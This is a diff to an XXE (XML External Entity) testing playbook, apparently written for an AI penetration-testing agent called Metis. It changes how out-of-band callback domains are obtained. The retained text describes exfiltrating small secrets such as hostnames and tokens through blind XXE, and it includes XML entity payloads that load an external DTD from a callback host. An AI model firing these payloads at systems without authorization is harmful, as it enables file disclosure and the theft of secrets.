@@ -49,7 +49,10 @@ XML External Entity injection is a parser-level failure that enables local file 
 
 - Blind XXE via parameter entities and external DTDs; confirm with DNS/HTTP callbacks
 - Encode data into request paths/parameters to exfiltrate small secrets (hostnames, tokens)
-- Use `interactsh-client -v` for the callback domain. Reference it as the
+- Use `configure_callback_endpoint()` to acquire a correlated OOB callback domain.
+  For remote targets, Metis automatically uses Interactsh to mint public OAST URLs and DNS
+  listeners. For local targets, it hosts custom DTD payloads on the local HTTP listener.
+  Reference it as the
   external DTD host (e.g. `<!ENTITY % ex SYSTEM "http://xyz.oast.fun/x.dtd">`)
   and read the DNS/HTTP hit on the interactsh stdout.
 
@@ -181,7 +184,7 @@ Testing XXE in hardened enterprise environments requires handling WAF inspection
 
 ### 1. Built-in OAST Listener Configuration
 Never attempt to execute external network CLI tools when testing blind XXE:
-- Call `configure_callback_endpoint(protocol="http")` or `configure_callback_endpoint(protocol="dns")` to register a correlated callback URI.
+- Call `configure_callback_endpoint()` to register a correlated callback URI. For remote targets, Metis automatically generates an internet-routable Interactsh domain; for local labs, it hosts an embedded HTTP listener.
 - Insert the generated domain or URL into the external entity definition:
   ```xml
   <!DOCTYPE test [ <!ENTITY % dtd SYSTEM "http://YOUR_CALLBACK_DOMAIN/eval.dtd"> %dtd; ]>
